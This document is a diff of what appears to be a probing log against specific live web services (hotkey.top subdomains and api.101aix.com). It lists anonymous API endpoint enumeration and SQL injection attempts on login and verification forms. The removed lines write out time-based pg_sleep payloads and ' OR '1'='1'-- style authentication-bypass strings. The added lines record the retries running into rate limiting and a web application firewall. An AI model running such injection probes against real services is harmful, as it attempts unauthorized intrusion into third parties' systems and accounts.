@@ -1,38 +1,22 @@
-=== g.hotkey.top anonymous endpoints
-/api/health -> {"status":"ok"}  CODE:200 TIME:0.194928
-/api/turnstile-config -> {"enabled":true,"site_key":"0x4AAAAAAHK_YMJD5It-MwD_","require_all_scopes":false,"action":"login"}  CODE:200 TIME:0.196236
-/api/announcements -> {"error":"请先登录","login_required":true}  CODE:401 TIME:0.201386
-/api/auth/google/url -> {"error":"请先登录","login_required":true}  CODE:401 TIME:0.198008
-/api/domains -> {"error":"请先登录","login_required":true}  CODE:401 TIME:0.195887
-/api/accounts?q=test&page=1&page_size=5 -> {"error":"请先登录","login_required":true}  CODE:401 TIME:0.195509
-/api/audit-logs?q=test -> {"error":"请先登录","login_required":true}  CODE:401 TIME:0.196581
-/api/principals -> {"error":"请先登录","login_required":true}  CODE:401 TIME:0.198275
-=== g.hotkey.top login baseline (wrong creds)
-{"error":"账号或密码错误"}  CODE:401 TIME:0.243212
-=== g.hotkey.top login SQLi timing (pg)
-u1 "' OR 1=(SELECT 1 FROM pg_sleep(4))-- " -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
-u2 "' OR 1=(SELECT 1 FROM pg_sleep(4))--" -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
-u3 'zztest3' -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
-u4 "zztest4'; SELECT pg_sleep(4);--" -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
-u5 "zztest5'||(SELECT '' FROM pg_sleep(4))||'" -> /bin/sh: 1: Syntax error: "(" unexpected (expecting ")")  | /bin/sh: 1: Syntax error: "(" unexpected (expecting ")") 
-u6 'zztest6' -> /bin/sh: 1: Syntax error: "(" unexpected (expecting ")")  | /bin/sh: 1: Syntax error: "(" unexpected (expecting ")") 
-u7 "' OR '1'='1'-- " -> /bin/sh: 1: Syntax error: Unterminated quoted string  | /bin/sh: 1: Syntax error: Unterminated quoted string 
-u8 "admin'-- " -> /bin/sh: 1: Syntax error: Unterminated quoted string  | /bin/sh: 1: Syntax error: Unterminated quoted string 
-u9 "admin' OR '1'='1'-- " -> /bin/sh: 1: Syntax error: Unterminated quoted string  | /bin/sh: 1: Syntax error: Unterminated quoted string 
-=== baseline again
-{"error":"账号或密码错误"}  CODE:401 TIME:0.244531
-=== a.hotkey.top / ast0.hotkey.top login endpoints
-a.hotkey.top /api/health {"service":"aws-bedrock-studio","status":"ok"}  CODE:200 TIME:0.195589
-a.hotkey.top /api/login {"error":"账号或密码错误"}  CODE:401 TIME:0.198158
-a.hotkey.top /api/status 404 page not found  CODE:404 TIME:0.194532
-ast0.hotkey.top /api/health {"error":{"code":401,"message":"Invalid or missing proxy API key","status":"UNAUTHENTICATED"}}  CODE:401 TIME:0.196529
-ast0.hotkey.top /api/login {"error":{"code":401,"message":"Invalid or missing proxy API key","status":"UNAUTHENTICATED"}}  CODE:401 TIME:0.194943
-ast0.hotkey.top /api/status {"error":{"code":401,"message":"Invalid or missing proxy API key","status":"UNAUTHENTICATED"}}  CODE:401 TIME:0.194799
-=== api.101aix.com New API login SQLi timing
-b -> <!doctype html> <meta charset="UTF-8"> <meta name="aliyun_waf_aa" content="ff926c7f07e45e2e487a29a6197d3460"> <meta name="aliyun_waf_bb" content="eade71455e2ad9c6d08b82bc7d98df8c"> <title></title> <me | tarea><script src="/u21pn7x6/r8lw5pzu/psk8uqfi"></script> CODE:200 TIME:0.257868
-p1 -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
-p2 -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
-p3 -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
-=== api.101aix.com verification email SQLi
-b -> {"message":"invalid SMTP account","success":false} CODE:200 TIME:0.120780 | {"message":"invalid SMTP account","success":false} CODE:200 TIME:0.120780
-p -> /bin/sh: 1: Syntax error: "(" unexpected  | /bin/sh: 1: Syntax error: "(" unexpected 
+=== g.hotkey.top login SQLi timing (pg_sleep 4)
+base -> {"error":"账号或密码错误"}  CODE:401 TIME:0.260603 | {"error":"账号或密码错误"}  CODE:401 TIME:0.260603
+u1 -> {"error":"账号或密码错误"}  CODE:401 TIME:0.248315 | {"error":"账号或密码错误"}  CODE:401 TIME:0.248315
+u2 -> {"error":"账号或密码错误"}  CODE:401 TIME:0.250449 | {"error":"账号或密码错误"}  CODE:401 TIME:0.250449
+u3 -> {"error":"账号或密码错误"}  CODE:401 TIME:0.232603 | {"error":"账号或密码错误"}  CODE:401 TIME:0.232603
+u4 -> {"error":"账号或密码错误"}  CODE:401 TIME:0.235106 | {"error":"账号或密码错误"}  CODE:401 TIME:0.235106
+u5 -> {"error":"登录失败次数过多，请稍后再试"}  CODE:429 TIME:0.198122 | {"error":"登录失败次数过多，请稍后再试"}  CODE:429 TIME:0.198122
+u6 -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.201017
+u7 -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.201939
+u8 -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.196378
+u9 -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.201149
+u10 -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.200605
+=== a.hotkey.top login SQLi
+base -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.206221
+u1 -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.201454
+u2 -> <html> <head><title>429 Too Many Requests</title></head> <body> <center><h1>429 Too Many Requests</h1></center> <hr><cen | er> <hr><center>nginx</center> </body> </html>  CODE:429 TIME:0.196487
+=== api.101aix.com New API login (aliyun waf?)
+base -> <!doctype html> <meta charset="UTF-8"> <meta name="aliyun_waf_aa" content="ff926c7f07e45e2e487a29a6197d3460"> <meta name="aliyun_waf_bb" content="eade71455e2ad9c6d08b82bc7d98df8c"> <title></title> <me | ipt src="/u21pn7x6/r8lw5pzu/psk8uqfi"></script> CODE:200 TIME:0.189516
+p1 -> <!doctype html> <meta charset="UTF-8"> <meta name="aliyun_waf_aa" content="ff926c7f07e45e2e487a29a6197d3460"> <meta name="aliyun_waf_bb" content="eade71455e2ad9c6d08b82bc7d98df8c"> <title></title> <me | ipt src="/u21pn7x6/r8lw5pzu/psk8uqfi"></script> CODE:200 TIME:0.122541
+=== api.101aix.com verification
+base -> {"message":"invalid SMTP account","success":false} CODE:200 TIME:0.032428 | essage":"invalid SMTP account","success":false} CODE:200 TIME:0.032428
+p -> <!doctypehtml><html lang="zh-cn"><meta charset="utf-8"><meta http-equiv="X-UA-Compatible"content="IE=edge,chrome=1"><meta name="data-spm"content="a3c0e"><title>405</title><style>a,body,div,h2,html,p{m | JWPkVyyeIdLSf0A=","_waf_698b2709":0}</textarea> CODE:405 TIME:0.025906
